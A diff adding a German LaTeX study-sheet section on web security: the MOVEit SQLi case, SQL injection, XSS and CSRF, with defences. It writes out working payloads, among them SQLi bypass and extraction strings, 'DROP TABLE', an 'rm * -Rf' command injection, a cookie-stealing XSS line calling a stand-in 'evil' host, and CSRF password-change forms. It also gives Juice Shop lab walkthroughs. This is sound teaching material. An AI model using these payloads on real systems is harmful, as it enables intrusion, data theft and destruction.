@@ -4366,6 +4366,328 @@ erlaubte Quellen.
 \end{subbox}
 
 % ============================================================================
+% SECTION: WEB-SECURITY II
+% ============================================================================
+\section{Web-Security II}
+\providecommand{\sq}{\textquotesingle}
+
+\begin{subbox}{Fallbeispiel: MOVEit Transfer (Mai 2023)}
+\textbf{Eine SQLi} in Dateitransfer-Software (Progress), aus dem
+Internet erreichbar: Zero-Day \textbf{CVE-2023-34362} (CVSS 9.8),
+Akteur \textbf{Cl0p} (TA505/FIN11).
+\begin{enumerate}
+    \item \textbf{SQL-Injection} in die Web-App
+    \item \textbf{Web-Shell} LEMURLOOT, getarnt als
+          \texttt{human2.aspx} (legitim: \texttt{human.aspx})
+    \item Befehle auf dem Server ausführen
+    \item \textbf{Datendiebstahl} (hochgeladene Dateien)
+    \item \textbf{Erpressung} via Leak-Seite, \textbf{ohne}
+          Verschlüsselung/Ransomware
+\end{enumerate}
+\textbf{Timeline:} 27.5.\ Ausnutzung $\to$ 31.5.\ Patch ($\Rightarrow$
+4 Tage ohne Schutz) $\to$ 2.6.\ CISA-KEV $\to$ 6.6.\ Bekennung $\to$
+7.6.\ Advisory AA23-158A. Laut Kroll testete Cl0p fast 2 Jahre.\\
+\textbf{Ausmass:} 2'773 Organisationen (78.9\,\% USA, 13.5\,\%
+Kanada), $\sim$96\,Mio.\ Personen.\\
+\textbf{Lehren:} eine Lücke im Web-Frontend genügt bis RCE;
+Standardsoftware trifft alle Kunden gleichzeitig; gestohlene Daten
+allein genügen als Druckmittel.
+\end{subbox}
+
+\subsection{Injection}
+
+\begin{mainbox}{Injection}
+\textbf{Definition:} nicht vertrauenswürdige Daten werden als Teil von
+\textbf{Code/Befehlen} an einen \textbf{Interpreter} geschickt.\\
+\textbf{Grundproblem:} Vermischung von \textbf{Daten und Code}; ohne
+klare Trennung überschreibt Input die Befehlssemantik.\\
+\textbf{Auswirkungen:} Datenleck, Auth-Bypass, Datenmanipulation,
+RCE, kompletter Server-Compromise.\\
+OWASP Top 10:2025 \textbf{A05} (XSS zählt auch dazu).
+\end{mainbox}
+
+\begin{mainbox}{SQLi: Login-Beispiel}
+\texttt{q = "SELECT * FROM users}\\
+\hspace*{2em}\texttt{WHERE user = \sq" + username + "\sq}\\
+\hspace*{2em}\texttt{AND password = \sq" + password + "\sq";}\\[2pt]
+Eingabe \texttt{username = \sq\ OR 1=1 --} ergibt:\\
+\texttt{WHERE user = \sq\sq\ OR 1=1 --\sq}\\
+\hspace*{2em}\texttt{AND password = \sq 1234\sq}\\[2pt]
+\texttt{\sq} schliesst den String, \texttt{OR 1=1} ist immer wahr,
+\texttt{--} kommentiert den Passwort-Check aus $\to$ alle Zeilen
+matchen, DB liefert die \textbf{erste} (oft \texttt{admin}).
+\end{mainbox}
+
+\begin{mainbox}{Klassische SQLi-Payloads}
+\renewcommand*{\arraystretch}{1.1}
+\setlength{\tabcolsep}{2pt}
+\begin{tabularx}{\linewidth}{@{}l>{\raggedright\arraybackslash}X@{}}
+\textbf{Auth-Bypass} & \texttt{\sq\ OR 1=1 --} \\
+ & \texttt{admin\sq\ --} (als bekannter User, ohne PW) \\
+\textbf{Extrahieren} & \texttt{\sq\ UNION SELECT username,}\\
+ & \texttt{\ \ password FROM users --} \\
+\textbf{Manipulieren} & \texttt{\sq; DROP TABLE t; --} \\
+\textbf{Blind (Time)} & \texttt{\sq\ OR IF(1=1,SLEEP(5),0) --} \\
+\end{tabularx}
+\end{mainbox}
+
+\begin{mainbox}{SQLi-Varianten}
+\begin{itemize}
+    \item \textbf{In-Band}: Resultat kommt über \textbf{denselben
+          Kanal} zurück.
+    \begin{itemize}
+        \item \emph{Error-based}: DB-Fehler verraten Schema/Daten
+        \item \emph{UNION-based}: Spalten per \texttt{UNION SELECT}
+              anhängen
+    \end{itemize}
+    \item \textbf{Blind}: kein Output, Info aus dem
+          \textbf{Verhalten} ableiten.
+    \begin{itemize}
+        \item \emph{Boolean-based}: Antwort variiert je nach
+              Wahrheitswert
+        \item \emph{Time-based}: \texttt{SLEEP(5)} /
+              \texttt{WAITFOR DELAY} $\to$ Antwortzeit
+    \end{itemize}
+    \item \textbf{Out-of-Band}: Exfiltration über
+          \textbf{separaten Kanal} (DNS-Lookup, HTTP-Request).
+\end{itemize}
+\end{mainbox}
+
+\begin{subbox}{Demo: Juice Shop}
+\textbf{Login als Admin:} E-Mail \texttt{\sq\ OR 1=1 --}, PW beliebig.\\
+\textbf{Login als Jim:}\\
+\texttt{jim@juice-sh.op\sq\ --}
+(Kommentar schneidet PW-Check ab, Filter matcht genau Jim).\\[2pt]
+\textbf{Schema auslesen} (via ZAP):\\
+\texttt{/rest/products/search?q=}
+\begin{enumerate}
+    \item \texttt{q=apple\sq} $\to$ \textbf{Error} verrät DB (SQLite)
+          und Query-Syntax
+    \item korrekt terminieren: \texttt{q=apple\%\sq))--}
+    \item \texttt{UNION SELECT 1}, \texttt{1,2}, \ldots\ bis kein
+          Fehler mehr: \textbf{Spaltenzahl muss gleich sein} (hier 9)
+    \item \texttt{\ldots))+UNION+SELECT+1,2,\ldots,8,}\\
+          \texttt{sql+FROM+sqlite\_master}\\
+          \texttt{+WHERE+type=\sq table\sq--}
+\end{enumerate}
+\end{subbox}
+
+\begin{mainbox}{Prepared Statements}
+\textbf{Hauptmassnahme:} Query mit Platzhalter, Wert separat gebunden.\\[2pt]
+\texttt{String q = "SELECT balance FROM}\\
+\hspace*{2em}\texttt{user\_data WHERE user\_name = ?";}\\
+\texttt{PreparedStatement ps =}\\
+\hspace*{2em}\texttt{conn.prepareStatement(q);}\\
+\texttt{ps.setString(1, custname);}\\
+\texttt{ResultSet rs = ps.executeQuery();}\\[2pt]
+Eingabe \texttt{\sq\ OR 1=1 --} wird als \textbf{ganzer String}
+gesucht und kann den Code nicht überschreiben $\to$ \textbf{strikte
+Trennung von Daten und Code}.
+\end{mainbox}
+
+\begin{mainbox}{Allow-List-Validierung}
+\texttt{switch(param) \{}\\
+\hspace*{2em}\texttt{case "CHF": cur = "CHF"; break;}\\
+\hspace*{2em}\texttt{case "EUR": cur = "EUR"; break;}\\
+\hspace*{2em}\texttt{default: throw new}\\
+\hspace*{4em}\texttt{InputValidationException(\ldots);\}}\\[2pt]
+Nur sinnvoll, wenn \textbf{alle möglichen Werte vorab bekannt} sind:
+Dropdown \checkmark, Passwort $\times$.
+\end{mainbox}
+
+\begin{mainbox}{Defense in Depth gegen SQLi}
+\begin{enumerate}
+    \item \textbf{Least Privilege} für DB-Account (kein
+          \texttt{DROP}/\texttt{FILE}, nur nötige Tabellen)
+    \item \textbf{Input-Validierung} (z.B.\ E-Mail-Format)
+    \item \textbf{WAF} als zusätzliche Schicht
+    \item \textbf{generische Fehlermeldungen}, keine SQL-Stack-Traces
+          an den Client
+\end{enumerate}
+Ergänzen, \textbf{ersetzen aber keine} Prepared Statements.
+\end{mainbox}
+
+\begin{mainbox}{OS Command Injection}
+\texttt{\$cmd = "ls ".\$\_GET[\sq modifiers\sq];}\\
+\texttt{\$out = exec(\$cmd);}\\[2pt]
+Erwartet: \texttt{?modifiers=-l}\\
+Angriff: \texttt{?modifiers=-l\%3B+rm+\%2A+-Rf}\\
+OS führt aus: \texttt{ls -l; rm * -Rf}\\[2pt]
+\textbf{Weitere Typen:} LDAP-, NoSQL-, XML-Injection, \ldots\ Gleiches
+Muster, gleiche Abwehr: Daten dürfen nie als Code interpretiert werden.
+\end{mainbox}
+
+\subsection{Cross-Site Scripting (XSS)}
+
+\begin{mainbox}{XSS}
+\textbf{Definition:} Angreifer schleust Schadcode (meist
+\textbf{JavaScript}) in eine Webseite ein, der im \textbf{Browser
+anderer Nutzer} ausgeführt wird. Gehört zu den Injection-Schwachstellen.\\
+\textbf{Grundproblem:} Input wird \textbf{unescaped} in HTML
+eingebettet.\\
+\textbf{Auswirkungen:} Session-Hijacking, Phishing im Kontext der
+Domain, Keylogging, Defacement, Krypto-Mining, Browser-Exploits.
+\end{mainbox}
+
+\begin{mainbox}{Die drei XSS-Typen}
+\textbf{Reflected:} Payload im \textbf{Request} (URL-Parameter,
+Formular), Server reflektiert ihn in der Antwort. Wirkt nur, wenn
+das Opfer den präparierten \textbf{Link öffnet} (Phishing).\\
+\texttt{echo "Gesucht: " . \$\_GET[\sq q\sq];}\\
+\texttt{?q=<script>fetch(\sq//evil/?c=\sq}\\
+\hspace*{2em}\texttt{+document.cookie)</script>}\\[3pt]
+\textbf{Stored/Persisted:} Payload wird im \textbf{Backend
+gespeichert} (Kommentar, Profil, Forum) und an \textbf{alle Besucher}
+ausgeliefert: \textbf{gefährlichste} Variante.\\
+\texttt{db.save(req.body.comment);}\\
+\texttt{<div>\{\{comment | safe\}\}</div>}\\[3pt]
+\textbf{DOM-based:} Lücke liegt komplett im
+\textbf{Client-JS}; Server sieht den Payload oft nie $\to$
+serverseitige Filter/WAF helfen nicht.
+Daten fliessen von einer \textbf{Source} (\texttt{location.hash},
+\texttt{document.URL}, \texttt{postMessage}) in einen \textbf{Sink}
+(\texttt{innerHTML}, \texttt{eval}, \texttt{document.write}).\\
+\texttt{el.innerHTML = "Hallo " + name;}\\
+\texttt{?name=<img src=x onerror=alert(1)>}
+\end{mainbox}
+
+\begin{subbox}{Demo: Juice Shop Suchfeld}
+Suchbegriff landet als \texttt{?q=} in der URL und ungefiltert in der
+Überschrift (Reflected/DOM).
+\begin{enumerate}
+    \item \texttt{<script>alert(document.cookie);}\\
+          \texttt{</script>} $\to$ \textbf{blockiert}
+          (Script-Tags gefiltert)
+    \item \texttt{<iframe src="javascript:}\\
+          \texttt{alert(document.cookie)">} $\to$ \textbf{Cookies
+          angezeigt}
+\end{enumerate}
+URL-Encoding des Payloads z.B.\ mit CyberChef. Lehre:
+\textbf{Blacklist-Filter} lassen sich umgehen.
+\end{subbox}
+
+\begin{mainbox}{Massnahmen gegen XSS}
+\begin{itemize}
+    \item \textbf{Kontextabhängiges Output Encoding}: je nach Ort
+          (HTML, Attribut, JS, CSS, URL) korrekt kodieren
+    \item \textbf{Input validieren}, bei erlaubtem HTML
+          \textbf{Sanitizing} (Skripte, Event-Handler entfernen)
+    \item \textbf{CSP}: erlaubte Skript-Quellen, blockiert v.a.\
+          Inline-Skripte (vgl.\ Web-Security I)
+    \item \textbf{HttpOnly}-Cookies: Session-Cookie nicht per JS
+          lesbar $\to$ kein Hijacking via XSS
+\end{itemize}
+\end{mainbox}
+
+\subsection{Cross-Site Request Forgery (CSRF)}
+
+\begin{mainbox}{CSRF}
+\textbf{Definition:} Angreifer bringt den Browser eines
+\textbf{authentisierten} Opfers dazu, eine ungewollte
+\textbf{zustandsändernde} Anfrage an die verwundbare App zu senden.\\
+\textbf{Grundproblem:} Browser hängt \textbf{Session-Cookies
+automatisch} an jede Anfrage an die Origin, auch wenn sie von einer
+\textbf{fremden Seite} ausgelöst wird.\\
+\textbf{Auswirkungen:} Aktionen im Namen des Opfers: Passwort ändern,
+Geld überweisen, Einstellungen ändern, Daten löschen.
+\end{mainbox}
+
+\begin{mainbox}{CSRF-Ablauf}
+Opfer ist bei \texttt{bank.ch} eingeloggt und öffnet
+\texttt{evil.com}:\\[2pt]
+\texttt{<form action="https://bank.ch/}\\
+\hspace*{2em}\texttt{transfer" method="POST">}\\
+\hspace*{1em}\texttt{<input name="to" value="mallory">}\\
+\hspace*{1em}\texttt{<input name="amount" value="9999">}\\
+\texttt{</form>}\\
+\texttt{<script>document.forms[0].submit()}\\
+\texttt{</script>}
+\begin{enumerate}
+    \item Browser sendet \texttt{Cookie: session=\ldots}
+          \textbf{automatisch} mit $\to$ Überweisung ausgeführt
+    \item kein XSS, kein gestohlener Token nötig
+    \item geht auch \textbf{ohne JS}: \texttt{<img>}, iframe, Link
+\end{enumerate}
+\end{mainbox}
+
+\begin{subbox}{Demo: Passwort ändern via CSRF}
+Endpoint: \texttt{GET /rest/user/change-password}\\
+\hspace*{2em}\texttt{?new=neu123\&repeat=neu123}\\
+\textbf{Anti-Patterns:} State-Change per \textbf{GET}, kein
+CSRF-Token, kein Old-Password-Check.\\
+Angriffsseite:\\
+\texttt{<img src="http://localhost:3000}\\
+\hspace*{2em}\texttt{/rest/user/change-password}\\
+\hspace*{2em}\texttt{?new=hacked\&repeat=hacked">}\\
+Opfer eingeloggt, öffnet Seite im gleichen Browser $\to$ Bild-Request
+mit Auth-Cookie $\to$ Passwort = \texttt{hacked}.
+\end{subbox}
+
+\begin{mainbox}{Massnahmen gegen CSRF}
+\begin{itemize}
+    \item \textbf{CSRF-Token}: eindeutig, pro zustandsändernder Anfrage,
+          \textbf{serverseitig geprüft}:\\
+          \texttt{<input type="hidden" name="csrf"}\\
+          \hspace*{2em}\texttt{value="a3f9...e21c">}\\
+          Server: \texttt{token == session.csrf\_token}
+    \item \textbf{SameSite}-Cookie: wird bei Cross-Site-Anfragen
+          nicht oder nur eingeschränkt mitgesendet
+    \item \textbf{Origin-/Referer-Header} prüfen: fremde Herkunft
+          blockieren
+    \item \textbf{kein GET} für Zustandsänderungen, nur POST/PUT/DELETE
+\end{itemize}
+\end{mainbox}
+
+\subsection{Häufige Fehler \& Zusammenfassung}
+
+\begin{mainbox}{Merkregeln}
+\textbf{Injection:} Daten werden als \textbf{Code} interpretiert.\\
+\textbf{XSS:} Code des Angreifers läuft im \textbf{Browser des
+Opfers}.\\
+\textbf{CSRF:} Angreifer \textbf{missbraucht} die Session des Opfers,
+\textbf{ohne sie zu stehlen}.
+\end{mainbox}
+
+\begin{subbox}{XSS vs.\ CSRF}
+\renewcommand*{\arraystretch}{1.1}
+\setlength{\tabcolsep}{2pt}
+\begin{tabularx}{\linewidth}{@{}l>{\raggedright\arraybackslash}X>{\raggedright\arraybackslash}X@{}}
+ & \textbf{XSS} & \textbf{CSRF} \\
+Wo & eigener Code auf der Ziel-Seite & Request von fremder Seite \\
+Nutzt & fehlendes Encoding & Auto-Cookies \\
+Abwehr & Encoding, CSP, HttpOnly & Token, SameSite \\
+\end{tabularx}\\[2pt]
+XSS hebelt CSRF-Schutz aus (Skript liest das Token).
+\end{subbox}
+
+\begin{subbox}{Häufige Fehler \& Tipps}
+\begin{itemize}
+    \item WAF, Input-Validierung, Escaping von Hand $\neq$ Ersatz für
+          \textbf{Prepared Statements}.
+    \item \texttt{UNION SELECT} braucht \textbf{gleiche Spaltenzahl}
+          $\to$ mit \texttt{1,2,3,\ldots} herantasten.
+    \item Blind SQLi: kein Output, aber Ja/Nein bzw.\ Antwortzeit.
+    \item Allow-List nur bei bekannter, endlicher Wertemenge.
+    \item DOM-XSS: Server-Filter nützen nichts, Payload bleibt im
+          Client.
+    \item Stored XSS ist gefährlicher als Reflected (trifft alle,
+          kein Klick nötig).
+    \item HttpOnly verhindert XSS nicht, nur den Cookie-Diebstahl.
+    \item CSRF braucht keinen Cookie-Diebstahl; GET muss
+          \textbf{seiteneffektfrei} sein.
+\end{itemize}
+\end{subbox}
+
+\begin{subbox}{Zusammenfassung}
+SQLi: \texttt{\sq\ OR 1=1 --}, In-Band/Blind/OOB $\to$ Prepared
+Statements + Least Privilege, generische Fehler $\cdot$ OS Command
+Injection gleiches Muster $\cdot$ XSS: Reflected, Stored, DOM $\to$
+Output Encoding, Sanitizing, CSP, HttpOnly $\cdot$ CSRF: Auto-Cookies
+$\to$ Token, SameSite, Origin-Check, kein GET $\cdot$ MOVEit: eine SQLi
+$\to$ 2'773 Orgs.
+\end{subbox}
+
+% ============================================================================
 % TIPS FOR AVOIDING OVERFULL BOXES
 % ============================================================================
 %
